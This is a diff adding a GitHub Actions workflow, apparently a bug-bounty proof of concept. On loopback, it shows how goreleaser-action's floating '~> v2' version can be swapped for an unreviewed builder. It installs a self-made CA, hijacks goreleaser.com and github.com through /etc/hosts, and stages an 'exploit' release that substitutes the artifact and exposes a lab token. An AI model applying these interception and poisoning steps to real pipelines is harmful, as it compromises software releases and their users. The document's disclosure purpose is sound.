@@ -1,0 +1,124 @@
+name: OSV floating GoReleaser supply-chain lab
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  controlled-release:
+    runs-on: ubuntu-latest
+    env:
+      LAB_TOKEN: ghs_lab_osv_482
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+
+      - name: Prepare exact pinned action and loopback HTTPS channel
+        run: |
+          set -euo pipefail
+          git clone --quiet https://github.com/goreleaser/goreleaser-action.git "${RUNNER_TEMP}/goreleaser-action"
+          git -C "${RUNNER_TEMP}/goreleaser-action" checkout --quiet f06c13b6b1a9625abc9e6e439d9c05a8f2190e94
+
+          lab_root="${RUNNER_TEMP}/osv-floating-lab"
+          channel_root="${lab_root}/channel"
+          mkdir -p "${channel_root}" "${lab_root}/toolcache" "${lab_root}/tmp"
+
+          openssl req -x509 -newkey rsa:2048 -nodes \
+            -keyout "${lab_root}/ca.key" -out "${lab_root}/ca.crt" \
+            -days 1 -subj '/CN=OSV Floating Builder Lab CA' >/dev/null 2>&1
+          openssl req -newkey rsa:2048 -nodes \
+            -keyout "${lab_root}/server.key" -out "${lab_root}/server.csr" \
+            -subj '/CN=goreleaser.com' >/dev/null 2>&1
+          printf 'subjectAltName=DNS:goreleaser.com,DNS:github.com\n' > "${lab_root}/server.ext"
+          openssl x509 -req -in "${lab_root}/server.csr" \
+            -CA "${lab_root}/ca.crt" -CAkey "${lab_root}/ca.key" -CAcreateserial \
+            -out "${lab_root}/server.crt" -days 1 -extfile "${lab_root}/server.ext" >/dev/null 2>&1
+
+          sudo cp "${lab_root}/ca.crt" /usr/local/share/ca-certificates/osv-floating-lab.crt
+          sudo update-ca-certificates >/dev/null
+          echo '127.0.0.1 goreleaser.com github.com' | sudo tee -a /etc/hosts >/dev/null
+
+          ./scripts/build_channel.sh "${channel_root}" baseline
+          sudo python3 scripts/https_server.py \
+            --root "${channel_root}" --cert "${lab_root}/server.crt" --key "${lab_root}/server.key" \
+            > "${lab_root}/https.log" 2>&1 &
+          echo "$!" > "${lab_root}/server.pid"
+
+          for attempt in 1 2 3 4 5; do
+            if curl --cacert "${lab_root}/ca.crt" -fsS https://goreleaser.com/releases.json >/dev/null; then
+              break
+            fi
+            [[ "${attempt}" -eq 5 ]] && exit 1
+            sleep 1
+          done
+
+          echo "LAB_ROOT=${lab_root}" >> "${GITHUB_ENV}"
+          echo "CHANNEL_ROOT=${channel_root}" >> "${GITHUB_ENV}"
+          echo "PINNED_ACTION=${RUNNER_TEMP}/goreleaser-action" >> "${GITHUB_ENV}"
+          echo "NODE_EXTRA_CA_CERTS=${lab_root}/ca.crt" >> "${GITHUB_ENV}"
+          echo "RUNNER_TOOL_CACHE=${lab_root}/toolcache" >> "${GITHUB_ENV}"
+
+      - name: START - verify pinned benign builder output
+        env:
+          GITHUB_TOKEN: ${{ env.LAB_TOKEN }}
+        run: |
+          set -euo pipefail
+          rm -rf dist
+          touch "${LAB_ROOT}/github-output" "${LAB_ROOT}/github-path" "${LAB_ROOT}/github-env"
+          env \
+            INPUT_DISTRIBUTION=goreleaser \
+            'INPUT_VERSION=~> v2' \
+            'INPUT_ARGS=release --clean' \
+            INPUT_WORKDIR=. \
+            'INPUT_INSTALL-ONLY=false' \
+            GITHUB_OUTPUT="${LAB_ROOT}/github-output" \
+            GITHUB_PATH="${LAB_ROOT}/github-path" \
+            GITHUB_ENV="${LAB_ROOT}/github-env" \
+            GITHUB_ACTIONS=true \
+            RUNNER_TEMP="${LAB_ROOT}/tmp" \
+            node "${PINNED_ACTION}/dist/index.js"
+          echo 'START: selected release builder and protected output follow'
+          cat dist/metadata.json
+          cat dist/osv-scanner
+          test "$(cat dist/osv-scanner)" = 'SAFE_OSV_RELEASE'
+
+      - name: EXPLOIT - publish higher supplier-controlled v2 builder
+        env:
+          GITHUB_TOKEN: ${{ env.LAB_TOKEN }}
+        run: |
+          set -euo pipefail
+          ./scripts/build_channel.sh "${CHANNEL_ROOT}" exploit
+          rm -rf dist
+          : > "${LAB_ROOT}/github-output"
+          : > "${LAB_ROOT}/github-path"
+          : > "${LAB_ROOT}/github-env"
+          echo 'EXPLOIT: the supplier channel now advertises v2.20.7 above reviewed v2.20.6'
+          cat "${CHANNEL_ROOT}/releases.json"
+          env \
+            INPUT_DISTRIBUTION=goreleaser \
+            'INPUT_VERSION=~> v2' \
+            'INPUT_ARGS=release --clean' \
+            INPUT_WORKDIR=. \
+            'INPUT_INSTALL-ONLY=false' \
+            GITHUB_OUTPUT="${LAB_ROOT}/github-output" \
+            GITHUB_PATH="${LAB_ROOT}/github-path" \
+            GITHUB_ENV="${LAB_ROOT}/github-env" \
+            GITHUB_ACTIONS=true \
+            RUNNER_TEMP="${LAB_ROOT}/tmp" \
+            node "${PINNED_ACTION}/dist/index.js"
+
+      - name: IMPACT - show substituted release artifact and token access
+        run: |
+          set -euo pipefail
+          echo 'IMPACT: the unreviewed higher v2 builder replaced the protected release output'
+          file dist/osv-scanner
+          cat dist/metadata.json
+          cat dist/osv-scanner
+          grep -F 'COMPROMISED_OSV_RELEASE user=bbounty@test.com token=ghs_lab_osv_482 build_marker=Run482-Db!' dist/osv-scanner
+          sha256sum dist/osv-scanner
+
+      - name: Cleanup loopback channel
+        if: always()
+        run: |
+          sudo kill "$(cat "${LAB_ROOT}/server.pid")" 2>/dev/null || true
